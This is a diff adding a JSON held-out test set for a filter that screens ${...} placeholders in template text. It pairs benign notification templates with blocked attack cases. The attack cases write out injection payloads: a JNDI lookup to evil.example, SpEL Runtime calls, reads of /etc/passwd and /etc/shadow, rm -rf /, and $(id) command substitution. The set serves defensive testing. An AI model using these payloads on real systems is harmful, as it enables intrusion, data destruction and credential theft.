@@ -1,0 +1,563 @@
+{
+ "schema_version": 1,
+ "description": "Held-out set for issue #305 (${...} placeholders in template text). Self-authored and synthetic. Benign cases (expect=allow) are notification and translation templates whose ${...} holds a plain or dotted name. Attack cases (expect=block) use shell operators, lookups, nested interpolation, shell-meaningful names, placeholders hiding commands, over-bound shapes and header positions. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+ "cases": [
+  {
+   "id": "ben-notification-body",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/notifications/templates/3",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "subject=%5B%7B%7Bproject.name%7D%7D%5D+Build+%23%7B%7Bbuild.id%7D%7D+%7B%7Bbuild.status%7D%7D&body=Hi+%7B%7Buser.first_name%7D%7D%2C%0A%0Abuild+%23%7B%7Bbuild.id%7D%7D+finished+after+%24%7Bduration%7D+s.%0ADetails%3A+%7B%7Bbuild.url%7D%7D",
+   "note": "the corpus case adm-007: a notification template whose body carries ${duration}"
+  },
+  {
+   "id": "ben-simple",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name}",
+   "note": "one plain placeholder in a sentence"
+  },
+  {
+   "id": "ben-dotted",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=took+${duration.seconds}+s",
+   "note": "a dotted name"
+  },
+  {
+   "id": "ben-two",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${user.first_name},+build+${build.id}+finished",
+   "note": "two placeholders"
+  },
+  {
+   "id": "ben-mixed-braces",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+{{user.name}},+after+${duration}+s.+Details:+{{build.url}}",
+   "note": "mustache placeholders beside a ${...} name"
+  },
+  {
+   "id": "ben-long-path",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${settings.notifications.email.enabled}+changed",
+   "note": "an eight-segment dotted path"
+  },
+  {
+   "id": "ben-name-64",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa}",
+   "note": "a 64-character name, at the bound"
+  },
+  {
+   "id": "ben-sentence",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name},+your+order+${order.id}+has+shipped.+Thanks!",
+   "note": "sentence punctuation around placeholders"
+  },
+  {
+   "id": "ben-multiline",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name},%0A%0Ayour+report+(${period})+is+ready.%0ABest+regards,%0A${sender}",
+   "note": "several lines"
+  },
+  {
+   "id": "ben-many",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${a}+${b}+${c}+${d}+${e}+${f}+updated",
+   "note": "six placeholders"
+  },
+  {
+   "id": "ben-name-chars",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${user_id_2}+and+${x1}",
+   "note": "underscores and digits in names"
+  },
+  {
+   "id": "ben-hash",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Build+#+${build.id}+finished",
+   "note": "a hash sign in the text"
+  },
+  {
+   "id": "ben-currency",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Your+price:+${total_price}+EUR",
+   "note": "a price line"
+  },
+  {
+   "id": "ben-mustache-only",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+{{user.first_name}}",
+   "note": "mustache placeholders only, allowed before the fix too"
+  },
+  {
+   "id": "ben-percent-only",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hallo+%{name}!",
+   "note": "percent placeholders only, allowed before the fix too"
+  },
+  {
+   "id": "ben-4k",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word ${name}",
+   "note": "a 4092-byte value, within the 4 KiB bound"
+  },
+  {
+   "id": "ben-both-forms",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${first}+and+{{second}}+and+${third.fourth}",
+   "note": "placeholder syntaxes mixed"
+  },
+  {
+   "id": "ben-repeat",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${user},+bye+${user}",
+   "note": "the same name twice"
+  },
+  {
+   "id": "ben-parens",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Report+(${period})+ready",
+   "note": "parentheses around a placeholder"
+  },
+  {
+   "id": "ben-json-template",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "subject": "[${repo}] build ${number} passed",
+    "body": "Hi ${user.name}, your build finished."
+   },
+   "note": "a JSON notification template"
+  },
+  {
+   "id": "ben-json-fields",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "greeting": "Hallo ${name}!",
+    "legal": "Copyright ${year} Example and Co."
+   },
+   "note": "translation fields in JSON"
+  },
+  {
+   "id": "atk-default-op",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${x:-y}",
+   "note": "bash default operator"
+  },
+  {
+   "id": "atk-assign-op",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${x:=y}",
+   "note": "bash assign-default operator"
+  },
+  {
+   "id": "atk-alt-op",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${x:+y}",
+   "note": "bash alternate-value operator"
+  },
+  {
+   "id": "atk-trim-suffix",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${file%25.txt}",
+   "note": "bash suffix trim"
+  },
+  {
+   "id": "atk-substitute",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${path//:/+}",
+   "note": "bash pattern substitution"
+  },
+  {
+   "id": "atk-length",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${%23x}",
+   "note": "bash length operator"
+  },
+  {
+   "id": "atk-case-op",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${x%5E%5E}",
+   "note": "bash case operator"
+  },
+  {
+   "id": "atk-ifs-path",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=cat${IFS}/etc/passwd",
+   "note": "IFS word-splitting around a path"
+  },
+  {
+   "id": "atk-ifs-plain",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=echo${IFS}pwned",
+   "note": "IFS alone"
+  },
+  {
+   "id": "atk-path-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${PATH}",
+   "note": "a shell-meaningful name"
+  },
+  {
+   "id": "atk-home-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${HOME}",
+   "note": "a shell-meaningful name"
+  },
+  {
+   "id": "atk-class-el",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${class}",
+   "note": "an expression-language class name"
+  },
+  {
+   "id": "atk-jndi",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${jndi:ldap://evil.example/x}",
+   "note": "a JNDI lookup"
+  },
+  {
+   "id": "atk-env-lookup",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${env:FLAG}",
+   "note": "a Spring environment lookup"
+  },
+  {
+   "id": "atk-sys-lookup",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${sys:user.dir}",
+   "note": "a system property lookup"
+  },
+  {
+   "id": "atk-nested",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${${x}}",
+   "note": "nested interpolation"
+  },
+  {
+   "id": "atk-nested-mid",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${ins${x}ert}",
+   "note": "interpolation inside a name"
+  },
+  {
+   "id": "atk-el-call",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${T(java.lang.Runtime)}",
+   "note": "an expression-language class call"
+  },
+  {
+   "id": "atk-call",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=${exec(1)}",
+   "note": "a call inside the placeholder"
+  },
+  {
+   "id": "atk-cmd-hidden",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=cat${x}/etc/passwd",
+   "note": "a placeholder hiding part of a command"
+  },
+  {
+   "id": "atk-rm-hidden",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=rm${x}+-rf+/",
+   "note": "a placeholder hiding part of a command"
+  },
+  {
+   "id": "atk-bin-prefix",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=/bin/${x}sh+-c+id",
+   "note": "a placeholder hiding a binary name"
+  },
+  {
+   "id": "atk-semicolon",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name};+id",
+   "note": "a command separator after a placeholder"
+  },
+  {
+   "id": "atk-andand",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name}+&&+cat+/etc/shadow",
+   "note": "shell operators after a placeholder"
+  },
+  {
+   "id": "atk-quote-subst",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name}+'$(id)'",
+   "note": "command substitution after a placeholder"
+  },
+  {
+   "id": "atk-dollar-word",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${name},+see+$config",
+   "note": "a bare dollar word beside a placeholder"
+  },
+  {
+   "id": "atk-long-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+${aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa}",
+   "note": "a 65-character name, over the bound"
+  },
+  {
+   "id": "atk-over-4k",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word word ${name}",
+   "note": "a 4107-byte value, over the 4 KiB bound"
+  },
+  {
+   "id": "atk-header-position",
+   "expect": "block",
+   "method": "POST",
+   "path": "/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded",
+    "X-Template": "Hi ${name}"
+   },
+   "body": "ok=1",
+   "note": "a placeholder in a header value never qualifies"
+  }
+ ]
+}
